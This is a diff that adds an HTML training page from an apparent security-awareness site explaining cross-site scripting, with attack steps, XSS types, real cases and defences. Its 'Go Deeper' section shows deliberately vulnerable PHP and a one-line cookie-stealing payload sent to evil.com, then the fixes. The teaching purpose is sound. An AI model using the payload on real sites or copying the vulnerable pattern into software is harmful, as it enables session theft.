@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <script src="../js/plan.js"></script>
+  <!-- Auth Guard -->
+  <script>
+    (function(){
+      var token = localStorage.getItem('token');
+      if(!token){
+        localStorage.setItem('redirectAfterLogin', window.location.href);
+        window.location.replace('login.html');
+      }
+    })();
+  </script>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>TriSecure — XSS Formation</title>
+  <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Outfit:wght@300;400;600;700;900&display=swap" rel="stylesheet"/>
+  <style>
+    :root {
+      --bg:#050810; --surface:#0a0f1e; --border:#111827;
+      --grid:rgba(0,200,255,0.03); --accent:#00c8ff;
+      --accent2:#ff4d6d; --accent3:#00ff99;
+      --text:#e4e9f5; --muted:#4a5568; --card-bg:#0d1525;
+      --c:#00c8ff; --cbg:rgba(0,200,255,0.08); --cborder:rgba(0,200,255,0.2);
+    }
+    *,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+    html{scroll-behavior:smooth}
+    body{background:var(--bg);color:var(--text);font-family:'Outfit',sans-serif;min-height:100vh;overflow-x:hidden}
+    body::before{content:'';position:fixed;inset:0;background-image:linear-gradient(var(--grid) 1px,transparent 1px),linear-gradient(90deg,var(--grid) 1px,transparent 1px);background-size:48px 48px;pointer-events:none;z-index:0}
+    .glow-orb{position:fixed;border-radius:50%;filter:blur(120px);pointer-events:none;z-index:0;opacity:0.15}
+    .glow-orb.one{width:600px;height:600px;background:var(--c);top:-200px;right:-100px}
+    /* NAVBAR */
+    nav{position:fixed;top:0;left:0;right:0;z-index:100;display:flex;align-items:center;justify-content:space-between;padding:0 40px;height:64px;background:rgba(5,8,16,0.92);backdrop-filter:blur(16px);border-bottom:1px solid var(--border)}
+    .nav-logo{font-family:'Share Tech Mono',monospace;font-size:18px;color:var(--accent);letter-spacing:2px;text-decoration:none;display:flex;align-items:center;gap:10px;white-space:nowrap;padding-right:24px;border-right:1px solid var(--border);margin-right:8px}
+    .nav-logo .shield{width:24px;height:24px;background:linear-gradient(135deg,var(--accent),var(--accent2));clip-path:polygon(50% 0%,100% 25%,100% 75%,50% 100%,0% 75%,0% 25%);display:inline-block;flex-shrink:0}
+    .nav-links{display:flex;align-items:center;gap:2px;flex:1}
+    .nav-link{font-family:'Share Tech Mono',monospace;font-size:12px;color:var(--muted);text-decoration:none;padding:8px 14px;border-radius:5px;transition:all 0.2s;white-space:nowrap}
+    .nav-link:hover{color:var(--text);background:rgba(255,255,255,0.05)}
+    .nav-link.active{color:var(--c);background:var(--cbg)}
+    .nav-badge{font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:2px;background:rgba(0,200,255,0.1);color:var(--c);border:1px solid var(--cborder);border-radius:3px;padding:3px 8px;margin-left:4px}
+    .nav-profile{position:relative;display:flex;align-items:center;gap:8px;padding:6px 12px;border-radius:5px;cursor:pointer;margin-left:auto;border:1px solid var(--border);background:var(--surface);transition:all 0.2s;user-select:none}
+    .nav-profile:hover{border-color:var(--cborder);background:var(--card-bg)}
+    .profile-avatar{width:26px;height:26px;border-radius:50%;background:linear-gradient(135deg,var(--accent),var(--accent2));display:flex;align-items:center;justify-content:center;font-family:'Share Tech Mono',monospace;font-size:11px;font-weight:700;color:#050810;flex-shrink:0}
+    .profile-name{font-family:'Share Tech Mono',monospace;font-size:12px;color:var(--text)}
+    .profile-caret{font-size:8px;color:var(--muted);transition:transform 0.2s}
+    .nav-profile.open .profile-caret{transform:rotate(180deg)}
+    .profile-dropdown{position:absolute;top:calc(100% + 8px);right:0;min-width:180px;background:var(--card-bg);border:1px solid var(--border);border-radius:8px;overflow:hidden;box-shadow:0 16px 40px rgba(0,0,0,0.5);opacity:0;pointer-events:none;transform:translateY(-8px);transition:all 0.2s}
+    .nav-profile.open .profile-dropdown{opacity:1;pointer-events:all;transform:translateY(0)}
+    .dropdown-item{display:block;padding:11px 16px;font-family:'Share Tech Mono',monospace;font-size:11px;color:var(--text);text-decoration:none;transition:background 0.15s}
+    .dropdown-item:hover{background:rgba(255,255,255,0.05)}
+    .dropdown-item.logout{color:var(--accent2)}
+    .dropdown-divider{height:1px;background:var(--border);margin:4px 0}
+    /* LAYOUT */
+    .page{position:relative;z-index:1;padding-top:64px;display:grid;grid-template-columns:220px 1fr;min-height:100vh}
+    .sidebar{position:sticky;top:64px;height:calc(100vh - 64px);overflow-y:auto;border-right:1px solid var(--border);padding:24px 16px;background:rgba(5,8,16,0.7);backdrop-filter:blur(8px)}
+    .sb-label{font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:3px;color:var(--muted);text-transform:uppercase;margin-bottom:12px}
+    .sl{font-size:12px;color:var(--muted);padding:8px 10px;border-radius:6px;transition:all 0.2s;display:flex;align-items:center;gap:8px;cursor:pointer;border:none;background:none;width:100%;text-align:left;margin-bottom:3px}
+    .sl:hover{color:var(--text);background:rgba(255,255,255,0.04)}
+    .sl.active{color:var(--c);background:var(--cbg)}
+    .dot{width:6px;height:6px;border-radius:50%;background:var(--border);flex-shrink:0;transition:background 0.2s}
+    .sl.active .dot{background:var(--c)}
+    .sb-divider{height:1px;background:var(--border);margin:16px 0}
+    .sb-progress{background:var(--card-bg);border:1px solid var(--border);border-radius:8px;padding:14px}
+    .sbp-label{font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:2px;color:var(--muted);margin-bottom:8px}
+    .sbp-bar{height:4px;background:var(--border);border-radius:2px;overflow:hidden;margin-bottom:6px}
+    .sbp-fill{height:100%;background:var(--c);border-radius:2px;width:0%;transition:width 0.6s}
+    .sbp-pct{font-family:'Share Tech Mono',monospace;font-size:10px;color:var(--c)}
+    .sb-btn{display:flex;align-items:center;justify-content:center;padding:10px;background:linear-gradient(135deg,#00c8ff,#0090cc);color:#050810;font-family:'Share Tech Mono',monospace;font-size:11px;font-weight:700;letter-spacing:1px;text-decoration:none;border-radius:6px;margin-top:14px;transition:all 0.25s;box-shadow:0 0 20px rgba(0,200,255,0.2)}
+    .sb-btn:hover{box-shadow:0 0 36px rgba(0,200,255,0.4);transform:translateY(-1px)}
+    /* CONTENT */
+    .content{padding:40px 48px 80px;max-width:800px}
+    /* HERO BANNER */
+    .f-hero{background:var(--cbg);border:1px solid var(--cborder);border-radius:14px;padding:32px 36px;margin-bottom:48px;display:flex;align-items:center;gap:24px;animation:fadeUp 0.5s ease both}
+    .fh-icon{font-size:48px;flex-shrink:0}
+    .fh-tag{font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:3px;color:var(--c);text-transform:uppercase;margin-bottom:8px}
+    .fh-title{font-size:26px;font-weight:900;letter-spacing:-0.5px;margin-bottom:8px}
+    .fh-sub{font-size:13px;color:#8899bb;line-height:1.7}
+    .fh-chips{display:flex;gap:10px;margin-top:14px;flex-wrap:wrap}
+    .chip{font-family:'Share Tech Mono',monospace;font-size:10px;color:var(--muted);background:rgba(255,255,255,0.03);border:1px solid var(--border);border-radius:3px;padding:3px 10px}
+    /* SECTIONS */
+    .section{margin-bottom:48px;scroll-margin-top:80px;animation:fadeUp 0.5s ease both}
+    .sec-num{font-family:'Share Tech Mono',monospace;font-size:10px;letter-spacing:3px;color:var(--c);text-transform:uppercase;margin-bottom:8px}
+    .sec-title{font-size:22px;font-weight:800;margin-bottom:16px;letter-spacing:-0.3px}
+    .st{font-size:15px;color:#9aaabb;line-height:1.85;margin-bottom:14px}
+    .st strong{color:var(--text)}
+    .st2{font-size:13px;color:#8899bb;line-height:1.7}
+    .st2 strong{color:var(--text)}
+    /* CALLOUTS */
+    .callout{border-radius:10px;padding:16px 20px;margin:18px 0;display:flex;gap:14px;align-items:flex-start}
+    .callout.info{background:rgba(0,200,255,0.06);border:1px solid rgba(0,200,255,0.15)}
+    .callout.warning{background:rgba(255,77,109,0.06);border:1px solid rgba(255,77,109,0.15)}
+    .callout.tip{background:rgba(0,255,153,0.06);border:1px solid rgba(0,255,153,0.15)}
+    .ci{font-size:18px;flex-shrink:0;margin-top:1px}
+    .ct{font-size:13px;line-height:1.75;color:#9aaabb}
+    .ct strong{color:var(--text)}
+    /* CARD GRID */
+    .card-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:14px;margin:18px 0}
+    .gc{background:var(--card-bg);border:1px solid var(--border);border-radius:10px;padding:18px;transition:border-color 0.2s}
+    .gc:hover{border-color:var(--cborder)}
+    .gi{font-size:22px;margin-bottom:8px}
+    .gt{font-size:13px;font-weight:700;margin-bottom:6px}
+    .gd{font-size:12px;color:var(--muted);line-height:1.6}
+    /* STEP LIST */
+    .step-list{display:flex;flex-direction:column;gap:14px;margin:18px 0}
+    .si{display:flex;gap:14px;align-items:flex-start}
+    .sn{min-width:30px;height:30px;border-radius:50%;background:var(--cbg);border:1px solid var(--cborder);display:flex;align-items:center;justify-content:center;font-family:'Share Tech Mono',monospace;font-size:11px;color:var(--c);flex-shrink:0;margin-top:2px}
+    /* PROTECT LIST */
+    .protect-list{display:flex;flex-direction:column;gap:10px;margin:18px 0}
+    .pi{display:flex;align-items:flex-start;gap:12px;background:var(--card-bg);border:1px solid var(--border);border-radius:8px;padding:14px 16px}
+    .picon{font-size:16px;flex-shrink:0;margin-top:1px}
+    .pi div{font-size:13px;color:#9aaabb;line-height:1.6}
+    .pi div strong{color:var(--text)}
+    /* FAKE EMAIL */
+    .fake-email{background:#030608;border:1px solid var(--cborder);border-radius:12px;overflow:hidden;margin:20px 0}
+    .fe-head{background:var(--cbg);padding:14px 18px;border-bottom:1px solid var(--cborder)}
+    .fe-row{font-size:12px;color:#8899bb;margin-bottom:4px;display:flex;gap:8px;flex-wrap:wrap;align-items:center}
+    .fe-label{font-family:'Share Tech Mono',monospace;font-size:10px;color:var(--muted);width:52px;flex-shrink:0}
+    .fe-body{padding:18px}
+    .fe-body p{font-size:13px;color:#9aaabb;line-height:1.8;margin-bottom:10px}
+    .fe-link{color:#4fc3f7;text-decoration:underline;word-break:break-all}
+    .rflag{background:rgba(255,77,109,0.15);border:1px solid rgba(255,77,109,0.3);border-radius:4px;padding:3px 8px;font-size:10px;color:#ff4d6d;font-family:'Share Tech Mono',monospace;margin-left:6px;cursor:help;white-space:nowrap}
+    /* GO DEEPER */
+    .go-deeper{margin-top:24px;border:1px solid var(--cborder);border-radius:10px;overflow:hidden}
+    .gd-head{background:var(--cbg);padding:16px 20px;display:flex;align-items:center;justify-content:space-between;cursor:pointer;user-select:none;transition:background 0.2s}
+    .gd-head:hover{filter:brightness(1.2)}
+    .gd-label{font-family:'Share Tech Mono',monospace;font-size:11px;letter-spacing:2px;color:var(--c)}
+    .gd-arrow{font-size:11px;color:var(--c);transition:transform 0.3s}
+    .gd-head.open .gd-arrow{transform:rotate(180deg)}
+    .gd-body{display:none;padding:24px;border-top:1px solid var(--cborder)}
+    .gd-body.open{display:block}
+    .code-label{font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:3px;color:var(--c);text-transform:uppercase;margin-bottom:8px}
+    .code-block{background:#020406;border:1px solid var(--cborder);border-radius:8px;padding:16px 18px;font-family:'Share Tech Mono',monospace;font-size:12px;line-height:1.8;overflow-x:auto;margin-bottom:4px;white-space:pre}
+    .c-red{color:#ff6b6b} .c-blue{color:#00c8ff} .c-green{color:#00ff99} .c-yellow{color:#ffb800} .c-gray{color:#4a5568}
+    /* CTA */
+    .cta-box{margin-top:56px;background:var(--cbg);border:1px solid var(--cborder);border-radius:14px;padding:36px;text-align:center}
+    .cta-box h3{font-size:22px;font-weight:800;margin-bottom:10px}
+    .cta-box p{font-size:14px;color:#8899bb;margin-bottom:24px;line-height:1.6}
+    .cta-btn{display:inline-flex;align-items:center;gap:8px;padding:13px 28px;border-radius:6px;font-family:'Share Tech Mono',monospace;font-size:12px;letter-spacing:1px;text-decoration:none;text-transform:uppercase;cursor:pointer;border:none;background:linear-gradient(135deg,#00c8ff,#0090cc);color:#050810;font-weight:700;box-shadow:0 0 24px rgba(0,200,255,0.2);transition:all 0.25s}
+    .cta-btn:hover{box-shadow:0 0 44px rgba(0,200,255,0.4);transform:translateY(-2px)}
+    @keyframes fadeUp{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:translateY(0)}}
+    @media(max-width:900px){.page{grid-template-columns:1fr}.sidebar{display:none}.content{padding:28px 20px 60px}nav{padding:0 20px}.nav-link{display:none}.profile-name{display:none}}
+  </style>
+</head>
+<body>
+<div class="glow-orb one"></div>
+<nav>
+  <a href="index.html" class="nav-logo"><span class="shield"></span>TRI<span style="color:var(--accent2)">SECURE</span></a>
+  <div class="nav-links">
+    <a href="index.html" class="nav-link">Home</a>
+    <a href="attacks.html" class="nav-link">Attacks</a>
+    <a href="xss-formation.html" class="nav-link active">Formation <span class="nav-badge">XSS</span></a>
+    <a href="xss-simulation.html" class="nav-link">Simulation</a>
+    <a href="xss-quiz.html" class="nav-link">Quiz</a>
+    <div class="nav-profile" onclick="toggleMenu()">
+      <div class="profile-avatar">U</div>
+      <span class="profile-name">Profile</span>
+      <span class="profile-caret">▼</span>
+      <div class="profile-dropdown">
+        <a href="dashboard.html" class="dropdown-item">📊 Dashboard</a>
+        <a href="#" class="dropdown-item">⚙️ Settings</a>
+        <div class="dropdown-divider"></div>
+        <a href="login.html" class="dropdown-item logout">🚪 Logout</a>
+      </div>
+    </div>
+  </div>
+</nav>
+<div class="page">
+  <aside class="sidebar">
+    <div class="sb-label">In this formation</div>
+    <button class="sl active" onclick="scrollTo('s1')"><span class="dot"></span>So... what is XSS?</button>
+<button class="sl " onclick="scrollTo('s2')"><span class="dot"></span>How does the attack happen?</button>
+<button class="sl " onclick="scrollTo('s3')"><span class="dot"></span>The 3 types of XSS</button>
+<button class="sl " onclick="scrollTo('s4')"><span class="dot"></span>Has this happened in real life?</button>
+<button class="sl " onclick="scrollTo('s5')"><span class="dot"></span>How to protect yourself</button>
+
+    <div class="sb-divider"></div>
+    <div class="sb-progress">
+      <div class="sbp-label">Reading Progress</div>
+      <div class="sbp-bar"><div class="sbp-fill" id="rProg"></div></div>
+      <div class="sbp-pct" id="rPct">0% read</div>
+    </div>
+    <a href="xss-simulation.html" class="sb-btn">Go to Simulation →</a>
+  </aside>
+  <main class="content">
+    <div class="f-hero">
+      <span class="fh-icon">⚡</span>
+      <div>
+        <div class="fh-tag">Formation · Module 1</div>
+        <h1 class="fh-title">Cross-Site Scripting (XSS)</h1>
+        <p class="fh-sub">Understand how attackers inject scripts into trusted websites — and how to recognize it before any damage is done.</p>
+        <div class="fh-chips">
+          <span class="chip">⏱ ~5 min read</span>
+          <span class="chip">🎯 Intermediate</span>
+          <span class="chip">⚡ XSS</span>
+        </div>
+      </div>
+    </div>
+    
+<div class="section" id="s1">
+  <div class="sec-num">// 01</div>
+  <h2 class="sec-title">So... what is XSS?</h2>
+  <p class="st">Imagine you are using a website — a comment section, a forum, or an online shop. You type something and it appears on the page. That's normal. But what if someone typed a <strong>piece of code instead of text</strong>, and that code actually ran in your browser without you knowing?</p>
+<p class="st">That is exactly what <strong>Cross-Site Scripting (XSS)</strong> is. An attacker finds a website that doesn't properly check what users type, injects a malicious script, and when you visit that page, the script runs in <em>your</em> browser — as if it came from the site you trust.</p>
+<div class="callout info"><span class="ci">💡</span><div class="ct"><strong>Think of it like this:</strong> You go to a restaurant and the menu says "Soup of the day: steal all your passwords." The restaurant didn't write that — someone else added it without the owner noticing. That is XSS.</div></div>
+  
+</div>
+<div class="section" id="s2">
+  <div class="sec-num">// 02</div>
+  <h2 class="sec-title">How does the attack happen?</h2>
+  <div class="step-list">
+<div class="si"><div class="sn">1</div><div><strong>Attacker finds a vulnerable field</strong><br><span class="st2">A search bar, comment box, or any form that displays user input back on the page without checking it.</span></div></div>
+<div class="si"><div class="sn">2</div><div><strong>Attacker types a script instead of text</strong><br><span class="st2">Instead of a normal message, they type JavaScript code. The website saves it without realizing it is dangerous.</span></div></div>
+<div class="si"><div class="sn">3</div><div><strong>You visit the page normally</strong><br><span class="st2">Your browser loads the page and automatically executes the hidden script — you see nothing unusual.</span></div></div>
+<div class="si"><div class="sn">4</div><div><strong>The script does the damage</strong><br><span class="st2">It can steal your session (logging you in without your password), redirect you to a fake site, or silently send your data to the attacker.</span></div></div>
+</div>
+<div class="callout warning"><span class="ci">⚠️</span><div class="ct"><strong>The scary part:</strong> The page looks completely normal while the script runs silently in the background. You will never see it.</div></div>
+  
+</div>
+<div class="section" id="s3">
+  <div class="sec-num">// 03</div>
+  <h2 class="sec-title">The 3 types of XSS</h2>
+  <div class="card-grid">
+<div class="gc"><div class="gi">💾</div><div class="gt">Stored XSS</div><div class="gd">The script is saved in the website's database permanently. Every user who visits gets attacked. The most dangerous type.</div></div>
+<div class="gc"><div class="gi">🔗</div><div class="gt">Reflected XSS</div><div class="gd">The script is hidden inside a link. When you click it, the site sends it straight back to your browser. Often delivered via phishing emails.</div></div>
+<div class="gc"><div class="gi">🌐</div><div class="gt">DOM-Based XSS</div><div class="gd">The script manipulates the page directly in your browser without even touching the server. Very hard to detect.</div></div>
+</div>
+  
+</div>
+<div class="section" id="s4">
+  <div class="sec-num">// 04</div>
+  <h2 class="sec-title">Has this happened in real life?</h2>
+  <p class="st">Yes — XSS is one of the most common web vulnerabilities in the world. Here are real cases:</p>
+<div class="card-grid">
+<div class="gc"><div class="gi">🐦</div><div class="gt">Twitter Worm (2010)</div><div class="gd">An XSS bug let a worm auto-retweet itself to millions of users without any click. It spread to 580,000 accounts in minutes.</div></div>
+<div class="gc"><div class="gi">🛒</div><div class="gt">Online Shops</div><div class="gd">Scripts injected in review sections steal payment details from every customer who visits a product page.</div></div>
+<div class="gc"><div class="gi">🏦</div><div class="gt">Banking Portals</div><div class="gd">XSS creates fake login forms on top of the real page, capturing passwords without users suspecting anything.</div></div>
+</div>
+  
+</div>
+<div class="section" id="s5">
+  <div class="sec-num">// 05</div>
+  <h2 class="sec-title">How to protect yourself</h2>
+  <div class="protect-list">
+<div class="pi"><span class="picon">🔄</span><div><strong>Keep your browser updated.</strong> Modern browsers have built-in protections. Always use the latest version.</div></div>
+<div class="pi"><span class="picon">🔒</span><div><strong>Log out when you are done.</strong> XSS targets your session. If you are not logged in, there is nothing to steal.</div></div>
+<div class="pi"><span class="picon">🔗</span><div><strong>Be careful with links in emails or messages.</strong> Reflected XSS is often delivered through a crafted link. If it looks suspicious, don't click.</div></div>
+<div class="pi"><span class="picon">🛡️</span><div><strong>Use a browser extension like uBlock Origin.</strong> It blocks many malicious scripts from running on pages you visit.</div></div>
+</div>
+<div class="callout tip"><span class="ci">✅</span><div class="ct"><strong>Good news:</strong> As a regular user, keeping your browser updated and logging out when done already puts you ahead of most people.</div></div>
+  
+<div class="go-deeper">
+  <div class="gd-head" onclick="toggleDeeper(this)">
+    <span class="gd-label">🔬 &nbsp; Go Deeper — For Professionals</span>
+    <span class="gd-arrow">▼</span>
+  </div>
+  <div class="gd-body"><p class="st2" style="margin-bottom:16px">Technical breakdown for developers and security professionals.</p>
+<div class="code-label">// Vulnerable PHP code — never do this</div>
+<div class="code-block"><span class="c-gray">// ❌ VULNERABLE</span>
+<span class="c-red">echo</span> <span class="c-yellow">"Hello, "</span> . <span class="c-blue">$_GET</span>[<span class="c-yellow">'name'</span>];
+<span class="c-gray">// Attacker visits: page.php?name=&lt;script&gt;document.location='http://evil.com?c='+document.cookie&lt;/script&gt;</span></div>
+<div class="code-label" style="margin-top:18px">// Fixed — always sanitize output</div>
+<div class="code-block"><span class="c-gray">// ✅ SAFE</span>
+<span class="c-red">echo</span> <span class="c-yellow">"Hello, "</span> . <span class="c-green">htmlspecialchars</span>(<span class="c-blue">$_GET</span>[<span class="c-yellow">'name'</span>], ENT_QUOTES, <span class="c-yellow">'UTF-8'</span>);</div>
+<div class="code-label" style="margin-top:18px">// Content Security Policy header (most powerful defense)</div>
+<div class="code-block">Content-Security-Policy: <span class="c-green">default-src 'self'</span>; <span class="c-blue">script-src 'self'</span>; <span class="c-yellow">object-src 'none'</span></div>
+<div class="code-label" style="margin-top:18px">// HttpOnly cookie flag — blocks XSS from reading session cookies</div>
+<div class="code-block">Set-Cookie: sessionId=abc123; <span class="c-green">HttpOnly</span>; <span class="c-blue">Secure</span>; <span class="c-yellow">SameSite=Strict</span></div></div>
+</div>
+</div>
+    <div class="cta-box">
+      <h3>Formation complete! 🎉</h3>
+      <p>Now it's time to experience this attack yourself in our safe simulation.</p>
+      <a href="xss-simulation.html" class="cta-btn">⚡ Start XSS Simulation →</a>
+    </div>
+  </main>
+</div>
+<script>
+  function toggleMenu(){document.querySelector('.nav-profile').classList.toggle('open')}
+  document.addEventListener('click',e=>{const p=document.querySelector('.nav-profile');if(p&&!p.contains(e.target))p.classList.remove('open')});
+  function scrollTo(id){document.getElementById(id).scrollIntoView({behavior:'smooth'})}
+  function toggleDeeper(h){h.classList.toggle('open');h.nextElementSibling.classList.toggle('open')}
+  window.addEventListener('scroll',()=>{
+    const c=document.querySelector('.content');if(!c)return;
+    const total=c.offsetHeight-window.innerHeight;
+    const scrolled=Math.max(0,-c.getBoundingClientRect().top);
+    const pct=Math.min(100,Math.round(scrolled/total*100));
+    document.getElementById('rProg').style.width=pct+'%';
+    document.getElementById('rPct').textContent=pct+'% read';
+    if(pct>=90){
+      const pr=JSON.parse(localStorage.getItem('tsProgress')||'{}');
+      if(!pr['xss'])pr['xss']=[];
+      pr['xss'].formation=true;
+      localStorage.setItem('tsProgress',JSON.stringify(pr));
+    }
+    const ids=[1, 2, 3, 4, 5];
+    ids.forEach((n,i)=>{
+      const el=document.getElementById('s'+n);if(!el)return;
+      if(el.getBoundingClientRect().top<120){
+        document.querySelectorAll('.sl').forEach(l=>l.classList.remove('active'));
+        document.querySelectorAll('.sl')[i]?.classList.add('active');
+      }
+    });
+  });
+</script>
+
+
+</body>
+</html>
